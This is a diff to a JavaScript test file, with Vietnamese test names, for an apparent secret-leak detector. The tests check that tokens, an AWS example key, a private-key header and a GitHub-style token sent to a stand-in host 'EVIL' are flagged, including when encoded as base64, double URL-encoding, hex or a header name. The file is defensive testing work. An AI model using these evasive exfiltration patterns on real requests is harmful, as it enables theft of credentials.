@@ -111,7 +111,22 @@ test('review #114: một đoạn base64 liền 8 MB không ném lỗi, khóa ở
   assert.deepEqual(await names(req(EVIL, 'POST', '/collect', dirty)), ['BANK_TOKEN']);
 });
 
-test('khóa giả đi đúng host của nó: không rò', async () => {
+test('khóa giả đi đúng host trong body/header: không rò; đưa vào URL query: rò', async () => {
   assert.deepEqual(await names(req('mock-bank', 'POST', '/transfer', { token: b64(FAKE) })), []);
-  assert.deepEqual(await names(req('mock-bank', 'GET', `/balance?t=${b64url(FAKE)}`)), []);
+  assert.deepEqual(await names(req('mock-bank', 'GET', `/balance?t=${b64url(FAKE)}`)), ['BANK_TOKEN']);
+});
+
+test('A4: khóa giả làm tên header, %xx hai lớp, hex encode → rò', async () => {
+  assert.deepEqual(await names(req(EVIL, 'GET', '/x', '', { [FAKE.toLowerCase()]: '1' })), ['?']);
+  assert.deepEqual(await names(req(EVIL, 'GET', `/x?k=${encodeURIComponent(encodeURIComponent(FAKE))}`)), ['BANK_TOKEN']);
+  assert.deepEqual(await names(req(EVIL, 'POST', '/collect', Buffer.from(FAKE, 'utf8').toString('hex'))), ['BANK_TOKEN']);
+});
+
+test('mẫu gitleaks: khóa AWS/private key lạ tới host lạ → rò; khóa GitHub tới GitHub → không', async () => {
+  const aws = 'AKIAIOSFODNN7EXAMPLE';
+  assert.deepEqual(await names(req(EVIL, 'POST', '/c', { k: aws })), ['aws-access-token']);
+  assert.deepEqual(await names(req(EVIL, 'POST', '/c', '-----BEGIN RSA PRIVATE KEY-----\nabc')), ['private-key']);
+  const pat = `ghp_${'a1B2'.repeat(9)}`;
+  assert.deepEqual(await names(req('api.github.com', 'POST', '/user/repos', { k: pat })), []);
+  assert.deepEqual(await names(req(EVIL, 'POST', '/c', { k: pat })), ['github-pat']);
 });
